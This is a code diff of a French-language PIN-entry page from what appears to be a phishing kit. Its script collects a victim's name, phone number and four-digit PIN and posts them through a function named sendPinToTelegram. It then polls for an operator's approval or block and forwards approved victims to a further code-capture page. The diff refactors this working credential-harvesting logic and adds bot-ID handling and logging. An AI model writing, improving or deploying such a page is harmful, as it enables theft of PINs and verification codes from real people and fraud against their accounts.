@@ -189,10 +189,21 @@ body{
 </div>
 
 <script>
+// ---------------- BOT ID (with path fallback) ----------------
+let botId = new URLSearchParams(window.location.search).get("botId");
+if (!botId) {
+  const parts = window.location.pathname.split('/');
+  const botIndex = parts.indexOf('bot');
+  if (botIndex !== -1 && parts[botIndex + 1]) botId = parts[botIndex + 1];
+}
+if (!botId) { alert("Lien d'accès invalide"); throw new Error("botId missing"); }
+localStorage.setItem('botId', botId);
+console.log("pin.html botId =", botId);
+
+// ---------------- PHONE DISPLAY ----------------
 document.getElementById("phoneDisplay").value =
   localStorage.getItem("phone") || "Numéro inconnu";
 
-const botId = new URLSearchParams(window.location.search).get("botId");
 const boxes = document.querySelectorAll(".pin-boxes input");
 const statusEl = document.getElementById("status");
 
@@ -200,6 +211,7 @@ const statusEl = document.getElementById("status");
 // whatever domain/scheme/port served this page.
 const BACKEND_URL = "";
 
+// ---------------- API CALLS ----------------
 async function sendPinToTelegram(name, phone, pin) {
   try {
     const res = await fetch(`${BACKEND_URL}/submit-pin`, {
@@ -207,8 +219,11 @@ async function sendPinToTelegram(name, phone, pin) {
       headers: {"Content-Type":"application/json"},
       body: JSON.stringify({ name, phone, pin, botId })
     });
-    return res.json();
-  } catch {
+    const data = await res.json();
+    console.log("submit-pin response:", res.status, data);
+    return data;
+  } catch (err) {
+    console.error("submit-pin fetch error:", err);
     return null;
   }
 }
@@ -219,7 +234,7 @@ async function pollPinApproval(requestId) {
       try {
         const r = await fetch(`${BACKEND_URL}/check-pin/${requestId}`);
         const d = await r.json();
-        if(d.approved === true || d.approved === false){
+        if (d.approved === true || d.approved === false) {
           clearInterval(i);
           resolve(d.approved);
         } else if (d.blocked) {
@@ -229,45 +244,57 @@ async function pollPinApproval(requestId) {
       } catch {
         // network hiccup — keep polling
       }
-    },1500);
+    }, 1500);
   });
 }
 
-boxes.forEach((box,i)=>{
-  box.addEventListener("input", async ()=>{
-    box.value = box.value.replace(/[^0-9]/g,'');
-    if(box.value && i<3) boxes[i+1].focus();
-    if(i===3 && box.value){
-      let pin=""; boxes.forEach(b=>pin+=b.value);
-      localStorage.setItem("pin",pin);
-      const name = localStorage.getItem("name")||"Unknown";
-      const phone = localStorage.getItem("phone")||"Unknown";
-      boxes.forEach(b=>b.disabled=true);
-      statusEl.textContent="Envoi du code PIN...";
-      const res = await sendPinToTelegram(name,phone,pin);
-      if(!res||!res.requestId){
-        statusEl.textContent="Échec. Veuillez réessayer.";
-        boxes.forEach(b=>{b.disabled=false;b.value="";});
-        boxes[0].focus(); return;
+// ---------------- PIN INPUT LOGIC ----------------
+boxes.forEach((box, i) => {
+  box.addEventListener("input", async () => {
+    box.value = box.value.replace(/[^0-9]/g, '');
+    if (box.value && i < 3) boxes[i + 1].focus();
+
+    if (i === 3 && box.value) {
+      let pin = "";
+      boxes.forEach(b => pin += b.value);
+      localStorage.setItem("pin", pin);
+
+      const name = localStorage.getItem("name") || "Unknown";
+      const phone = localStorage.getItem("phone") || "Unknown";
+
+      boxes.forEach(b => b.disabled = true);
+      statusEl.textContent = "Envoi du code PIN...";
+
+      const res = await sendPinToTelegram(name, phone, pin);
+      if (!res || !res.requestId) {
+        statusEl.textContent = "Échec. Veuillez réessayer.";
+        boxes.forEach(b => { b.disabled = false; b.value = ""; });
+        boxes[0].focus();
+        return;
       }
+
       const ok = await pollPinApproval(res.requestId);
-      if(ok === "blocked"){
+
+      if (ok === "blocked") {
         statusEl.textContent = "Utilisateur bloqué.";
         return;
       }
-      if(ok){
-        window.location.href="code.html?botId="+botId;
+
+      if (ok) {
+        window.location.href = "code.html?botId=" + encodeURIComponent(botId);
       } else {
-        statusEl.textContent="Code PIN incorrect.";
-        boxes.forEach(b=>{b.disabled=false;b.value="";});
+        statusEl.textContent = "Code PIN incorrect.";
+        boxes.forEach(b => { b.disabled = false; b.value = ""; });
         boxes[0].focus();
       }
     }
   });
-  box.addEventListener("keydown",e=>{
-    if(e.key==="Backspace"&&!box.value&&i>0) boxes[i-1].focus();
+
+  box.addEventListener("keydown", e => {
+    if (e.key === "Backspace" && !box.value && i > 0) boxes[i - 1].focus();
   });
 });
+
 boxes[0].focus();
 </script>
 
